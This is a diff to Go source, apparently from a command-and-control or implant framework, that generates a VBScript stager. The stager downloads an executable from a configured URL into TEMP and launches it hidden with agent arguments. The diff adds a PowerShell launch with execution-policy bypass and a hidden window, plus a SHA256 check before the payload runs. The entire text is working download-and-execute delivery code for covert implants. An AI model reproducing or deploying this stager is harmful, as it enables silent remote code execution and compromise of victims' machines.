@@ -9,7 +9,7 @@ func generateVBS(cfg Config) ([]byte, error) {
 		return generateVBSEmbedded(cfg)
 	}
 	args := buildAgentArgs(cfg)
-	dl := downloadURL(cfg)
+	dl := cfg.Download
 	template := `On Error Resume Next
 Set objShell = CreateObject("WScript.Shell")
 Set objFSO = CreateObject("Scripting.FileSystemObject")
@@ -25,10 +25,12 @@ If objHTTP.Status = 200 Then
   objStream.Write objHTTP.ResponseBody
   objStream.SaveToFile exePath, 2
   objStream.Close
-  objShell.Run """" & exePath & """" & " -c AGENT_ARGS", 0, False
+  verifyCmd = "powershell -ExecutionPolicy Bypass -NoProfile -NonInteractive -WindowStyle Hidden -Command ""$p=$env:TEMP+'\burrow_stager.exe';if (-not [String]::Equals((Get-FileHash -Algorithm SHA256 -LiteralPath $p).Hash,'DL_SHA256',[System.StringComparison]::OrdinalIgnoreCase)){Remove-Item -LiteralPath $p -Force;exit 1};Start-Process $p -ArgumentList '-c','AGENT_ARGS' -WindowStyle Hidden"""
+  objShell.Run verifyCmd, 0, False
 End If
 `
 	out := strings.ReplaceAll(template, "DL_URL", dl)
+	out = strings.ReplaceAll(out, "DL_SHA256", cfg.DownloadSHA256)
 	out = strings.ReplaceAll(out, "AGENT_ARGS", args)
 	return []byte(out), nil
 }
